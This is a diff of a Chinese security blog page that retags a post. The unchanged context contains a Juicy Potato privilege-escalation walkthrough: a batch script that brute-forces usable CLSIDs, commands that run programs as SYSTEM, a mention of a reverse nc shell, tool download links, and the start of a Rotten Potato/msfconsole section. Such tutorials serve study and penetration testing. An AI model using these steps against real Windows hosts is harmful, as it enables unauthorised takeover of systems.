@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,提权,提权,webshell,JuicyPotato," />
+    <meta name="keywords" content="提权,提权,GetShell," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%8F%90%E6%9D%83/">
+            提权
           </a>
       </span>
     
@@ -262,18 +262,18 @@
 <p>2.执行bat文件确定能利用的CLSID，最后执行完成后会在当前目录下生成一个result.log文件，里面的system clsid 就是可以使用的,可以选择里面的CLSID进行提权</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line">项目下载地址:</span><br><span class="line">https://github.com/shanfenglan/test/blob/master/juicypotato/1.bat</span><br><span class="line">直接执行bat脚本</span><br><span class="line"></span><br><span class="line">脚本内容：</span><br><span class="line">@echo off</span><br><span class="line">:: Starting port, you can change it</span><br><span class="line">set /a port=9999</span><br><span class="line">SETLOCAL ENABLEDELAYEDEXPANSION</span><br><span class="line"></span><br><span class="line">FOR /F %%i IN (CLSID.list) DO (</span><br><span class="line">   echo %%i !port!</span><br><span class="line">   juicypotato.exe -z -l !port! -c %%i &gt;&gt; result.log</span><br><span class="line">   set RET=!ERRORLEVEL!</span><br><span class="line">   :: echo !RET!</span><br><span class="line">   if &quot;!RET!&quot; == &quot;1&quot;  set /a port=port+1</span><br><span class="line">)</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/016/image-20210504121053000.png" alt="image-20210504121053000"></p>
+<p><img src="/images/notes/014/image-20210504121053000.png" alt="image-20210504121053000"></p>
 <p>3.使用Juicypotato 提权</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">项目下载地址:分为webshellpotato,与用户系统的potato </span><br><span class="line">https://github.com/shanfenglan/test/tree/master/juicypotato</span><br><span class="line">使用方法：web.exe -p &quot;执行的命令&quot; -c CLSID</span><br><span class="line">web.exe -p &quot;whoami&quot; -c CLSID</span><br><span class="line">可以看到提权成功，反弹nc 得到system权限</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/016/image-20210504121053001.png" alt="image-20210504121053001"></p>
-<p><img src="/images/notes/016/image-20210504121053002.jpg" alt="image-20210504121053002"></p>
-<p><img src="/images/notes/016/image-20210504121053003.jpg" alt="image-20210504121053003"></p>
+<p><img src="/images/notes/014/image-20210504121053001.png" alt="image-20210504121053001"></p>
+<p><img src="/images/notes/014/image-20210504121053002.jpg" alt="image-20210504121053002"></p>
+<p><img src="/images/notes/014/image-20210504121053003.jpg" alt="image-20210504121053003"></p>
 <p>参考资料：<br>1.<br><a target="_blank" rel="noopener" href="https://blog.csdn.net/weixin_42176827/article/details/113324152?utm_medium=distribute.pc_relevant.none-task-blog-baidujs_baidulandingword-0&spm=1001.2101.3001.4242">https://blog.csdn.net/weixin_42176827/article/details/113324152?utm_medium=distribute.pc_relevant.none-task-blog-baidujs_baidulandingword-0&amp;spm=1001.2101.3001.4242</a><br>2.<br><a target="_blank" rel="noopener" href="https://blog.csdn.net/qq_41874930/article/details/109766105">https://blog.csdn.net/qq_41874930/article/details/109766105</a></p>
 <h3 id="potato-烂土豆提权（ms16-075）"><a href="#potato-烂土豆提权（ms16-075）" class="headerlink" title="potato 烂土豆提权（ms16-075）"></a>potato 烂土豆提权（ms16-075）</h3><p>上传potato 提权可执行文件到目标机器上。<br>这里使用msfconsole进行提权</p>
-<p><img src="/images/notes/016/image-20210504090501000.png" alt="image-20210504090501000"></p>
+<p><img src="/images/notes/014/image-20210504090501000.png" alt="image-20210504090501000"></p>
 <p>1.msf 加载incognito功能</p>
-<p><img src="/images/notes/016/image-20210504090501001.png" alt="image-20210504090501001"></p>
+<p><img src="/images/notes/014/image-20210504090501001.png" alt="image-20210504090501001"></p>
 
     </div>
   </div>
@@ -320,14 +320,8 @@
           </span>
           
           <span class="span--tag">
-            <a href="/tags/webshell/">
-              #webshell
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/JuicyPotato/">
-              #JuicyPotato
+            <a href="/tags/GetShell/">
+              #GetShell
             </a>
           </span>
           
